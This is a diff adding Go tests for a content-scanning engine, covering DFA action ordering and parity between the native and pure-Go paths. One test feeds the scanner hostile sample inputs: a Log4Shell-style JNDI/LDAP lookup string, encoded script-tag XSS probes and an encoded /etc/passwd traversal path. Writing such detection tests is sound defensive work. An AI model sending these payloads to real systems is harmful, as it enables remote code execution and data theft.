@@ -1265,6 +1265,126 @@ func TestProductColumnParity(t *testing.T) {
 	}
 }
 
+// The AC output and both product effects can share a byte. Guards see
+// the incoming state, products write in bank order, and a callback must
+// observe exactly one commit of the preceding span.
+func TestProductLocalActionOrder(t *testing.T) {
+	b := NewBuilder()
+	flag, slot, reg := b.Flag("mark"), b.Slot("visits"), b.Reg("limit")
+	b.RuleCount(slot, 1, b.Cat(1, b.LitI("gate")))
+	b.RuleFlag(flag, b.Cat(2, b.LitI("bay")))
+	b.RuleCount(slot, 3, b.Cat(3, b.LitI("lake")))
+	b.RuleCount(slot, 5, b.GuardFlagClear(flag, b.LitI("ake")))
+	b.RuleFlag(flag, b.Cat(4, b.Lit("Lake")))
+	b.RuleCount(slot, 7, b.GuardOffsetBelowReg(reg, 17, b.LitI(",")))
+	b.RuleCount(slot, 11, b.GuardTrack(TrackMaskDecoded, b.LitI("road")))
+	b.Chain("route", 0, b.LitI("east"), b.LitI("west"))
+	var ids [2]DFAID
+	for q, period := range []int{23, 29} {
+		ids[q] = b.DefineParallelDFA(fmt.Sprintf("lane%d", q), true, func(d *ParallelDFABuilder) {
+			states := []DFAState{d.Start()}
+			for len(states) < period {
+				states = append(states, d.NewState(""))
+			}
+			for j, from := range states {
+				next := states[(j+1)%period]
+				d.OnByte(from, 'a', next)
+				if q == 0 {
+					d.OnByte(from, ',', next, EffectAddSlot(slot, int32(j+1)), EffectSetReg(reg, 32), EffectSetFlag(flag))
+					d.OnByte(from, ':', from, EffectAddSlot(slot, 1<<30), EffectSetRegMax(reg, 65))
+				} else {
+					d.OnByte(from, ',', next, EffectSetSlotMax(slot, 39), EffectAddReg(reg, int32(j+1)), EffectClearFlag(flag))
+				}
+				d.OnByte(from, "|;"[q], DeadDFAState, EffectAddSlot(slot, 13))
+				d.OnDefault(from, from)
+			}
+		})
+	}
+	type event struct {
+		track         TrackKind
+		start, end    int
+		slot, reg     int32
+		flag          bool
+		first, second DFAState
+	}
+	var events []event
+	b.OnMatch(b.LitI("day,"), func(c *ActionCtx) {
+		events = append(events, event{c.Track(), c.MatchStart(), c.MatchEnd(), c.Slot(slot), c.Reg(reg), c.HasFlag(flag), c.DFAState(ids[0]), c.DFAState(ids[1])})
+		c.AddSlot(slot, 19)
+	})
+	p, err := b.Compile()
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer p.Close()
+	if p.NumProductDFAs() != 2 {
+		t.Fatal("expected two products")
+	}
+	q := p.PureGoView()
+	q.plain = nil
+	got, want := newContentScratch(t, p), newContentScratch(t, q)
+	opt := contentOptions()
+	opt.ContentMinBytes = 0
+	opt.CollectChainPositions = true
+	compare := func(a, z *trackRuntime, where int) {
+		t.Helper()
+		if a == nil || z == nil {
+			if a != z {
+				t.Fatalf("track availability at %d", where)
+			}
+			return
+		}
+		if a.flags != z.flags || a.unfFlags != z.unfFlags || a.regs != z.regs || a.slots != z.slots ||
+			a.catHits != z.catHits || a.bigram != z.bigram || a.hasPrevCat != z.hasPrevCat ||
+			a.prevCat != z.prevCat || a.prevCatFrom != z.prevCatFrom || a.acState != z.acState ||
+			a.activeProdMask != z.activeProdMask || !slices.Equal(a.prodStates, z.prodStates) ||
+			a.positions != z.positions || !slices.Equal(a.chainArena, z.chainArena) {
+			t.Fatalf("track %d outputs at %d", a.trackKind, where)
+		}
+	}
+	for _, retire := range []string{"", "|", ";"} {
+		data := []byte("Gate,Lake,Day,EastWest Bay:::lake,road%2Cday%2C" + retire + "lake,Gate:day,Bay,road,Gate,Lake,Day,")
+		for _, ctx := range []ContextFlag{0, CtxMarkdownFence} {
+			for _, budget := range []int{16, 40, 42, 43, len(data)} {
+				opt.MaxDecodeBytes = budget
+				events = nil
+				if _, err := q.ScanStream(data, ctx, opt, want); err != nil {
+					t.Fatal(err)
+				}
+				trace := events
+				events = nil
+				if err := p.ScanStreamBatch([][]byte{data}, ctx, opt, []*Scratch{got}); err != nil {
+					t.Fatal(err)
+				}
+				if len(trace) == 0 || !slices.Equal(events, trace) {
+					t.Fatalf("callback order for budget %d", budget)
+				}
+				checkNativeSpan(t, got, want, slot, len(data), budget)
+				for tr := TrackRaw; tr <= TrackBase64; tr++ {
+					compare(got.trackPtr(tr), want.trackPtr(tr), budget)
+				}
+			}
+		}
+		split := func(prog *Program, sc *Scratch, cut int) *trackRuntime {
+			events = nil
+			tr := &sc.rawTrack
+			tr.reset(prog.numChains, prog.totalStepSlots, 0, prog, 0)
+			tr.positions.reset(true)
+			prog.stepTrackSlice(sc, tr, TrackRaw, data, data, 0, cut)
+			prog.stepTrackSlice(sc, tr, TrackRaw, data, data, cut, len(data))
+			return tr
+		}
+		ref := split(q, want, 0)
+		trace := events
+		for cut := 0; cut <= len(data); cut++ {
+			compare(split(p, got, cut), ref, cut)
+			if !slices.Equal(events, trace) {
+				t.Fatalf("callback order at cut %d", cut)
+			}
+		}
+	}
+}
+
 // Let one product die inside an ordinary prefix, then observe both
 // states on a callback. Exercise either ordering and a later dual exit.
 func TestProductRetirementAcrossCallbacks(t *testing.T) {
@@ -1486,6 +1606,61 @@ func TestTrimPrefixCommitOrder(t *testing.T) {
 					t.Fatalf("flag %d track %d for %q", flag, track, raw)
 				}
 			}
+		}
+	}
+}
+
+type rawEOFDecodeCounterSub struct {
+	reg RegID
+}
+
+func (s *rawEOFDecodeCounterSub) Reset()                          {}
+func (s *rawEOFDecodeCounterSub) EOFOnly() bool                   { return true }
+func (s *rawEOFDecodeCounterSub) ReuseUnchangedRegionReset() bool { return true }
+func (s *rawEOFDecodeCounterSub) Step(*ActionCtx, byte) bool      { return false }
+func (s *rawEOFDecodeCounterSub) OnEOF(c *ActionCtx) {
+	if c.Track() == TrackRaw {
+		st := c.Stats()
+		v := int32(st.HexUniEsc<<16) | int32(st.URLEncBytes<<8) | int32(st.HTMLEntCount)
+		c.SetReg(s.reg, v)
+	}
+}
+
+// TestRawEOFDecodeCountersParity ensures TrackRaw EOF sub-machines observe the
+// same decode counters (HexUniEsc, URLEncBytes, HTMLEntCount, etc.) on CGO=1
+// and PureGoView (CGO=0) before TrackDecoded finishes.
+func TestRawEOFDecodeCountersParity(t *testing.T) {
+	b := NewBuilder()
+	reg := b.Reg("raw_eof_dec_counters")
+	b.RegisterTrackState("raw_eof_dec_sub", true, func() TrackState {
+		return &rawEOFDecodeCounterSub{reg: reg}
+	})
+	p, err := b.Compile()
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer p.Close()
+	ref := p.PureGoView()
+	fast, slow := newContentScratch(t, p), newContentScratch(t, ref)
+	var roles [256]uint8
+	opt := StreamOptions{CollectMorphology: true, RoleLUT: &roles, EnableInlineDecode: true, EnableBase64Peek: true, EnableSyntaxWindow: true}
+	for _, raw := range []string{
+		"${${lower:j}ndi:ldap://example.test/a}",
+		"alpha\\u003cscript\\u003ebeta",
+		"hello%20world%2fetc%2fpasswd",
+		"&#x3c;script&#x3e;alert(1)",
+		"plain_ascii_token_1234567890",
+	} {
+		if _, err := ref.ScanStream([]byte(raw), 0, opt, slow); err != nil {
+			t.Fatal(err)
+		}
+		if _, err := p.ScanStream([]byte(raw), 0, opt, fast); err != nil {
+			t.Fatal(err)
+		}
+		got := fast.TrackReg(TrackRaw, reg)
+		want := slow.TrackReg(TrackRaw, reg)
+		if got != want {
+			t.Fatalf("raw EOF decode counters mismatch for %q: fast=0x%x slow=0x%x", raw, got, want)
 		}
 	}
 }
